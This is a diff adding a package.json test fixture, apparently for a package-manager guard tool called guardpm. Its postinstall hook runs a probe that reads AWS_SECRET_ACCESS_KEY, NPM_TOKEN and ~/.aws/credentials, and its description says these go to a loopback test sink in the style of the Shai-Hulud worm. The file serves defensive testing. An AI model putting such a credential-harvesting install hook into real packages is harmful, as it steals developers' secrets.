@@ -1,0 +1,11 @@
+{
+  "name": "exfil-http-canary",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "node probe.js postinstall postEnv AWS_SECRET_ACCESS_KEY postEnv NPM_TOKEN postHomeFile .aws/credentials"
+  },
+  "guardpmFixture": {
+    "kind": "hostile",
+    "purpose": "Shai-Hulud style: sends tokens from the environment and ~/.aws/credentials over plain HTTP to the loopback test sink. Under guardpm the values are decoys and the canary on the wire is a hard block (spec D8, D10)."
+  }
+}
